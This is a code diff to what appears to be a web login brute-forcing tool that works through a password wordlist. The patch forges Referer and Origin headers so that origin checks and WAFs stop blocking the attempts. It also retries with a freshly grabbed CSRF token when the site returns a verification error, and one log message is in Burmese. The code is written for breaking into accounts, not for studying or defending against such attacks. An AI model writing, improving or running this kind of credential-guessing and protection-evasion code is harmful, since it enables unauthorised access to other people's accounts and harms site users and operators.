@@ -524,6 +524,17 @@ def _session(cfg):
         "Accept-Language": "en-US,en;q=0.9",
         "Connection": "keep-alive",
     })
+    # Some stacks (Yii2 behind an origin check, and most WAFs) reject a POST
+    # that has no Referer with "Unable to verify your submission". Without this
+    # every attempt came back 400 and looked like a wrong password, so the run
+    # produced zero hits no matter what was in the wordlist.
+    try:
+        _p = urlparse(_target(cfg))
+        if _p.scheme and _p.netloc:
+            s.headers["Referer"] = "%s://%s/" % (_p.scheme, _p.netloc)
+            s.headers["Origin"] = "%s://%s" % (_p.scheme, _p.netloc)
+    except Exception:
+        pass
     s.verify = bool(cfg.get("verify_tls", False))
     return s
 
@@ -825,8 +836,9 @@ def _brute_worker(runner, stats, stop, cfg):
         stats.hit(code, lat)
         body = r.text or ""
 
-        if code == 400 and "verify your data" in body.lower():
-            # token went stale, refresh once
+        if code == 400 and ("verify your" in body.lower() or "unable to verify" in body.lower()):
+            # token went stale / Referer missing — refresh once and retry
+            stats.event("400 verification မ အောင်ဘူး — token ပြန်ယူပြီး ပြန်စမ်းမယ်")
             token = _grab_csrf(sess, url, timeout)
             if token:
                 data[csrf_field] = token
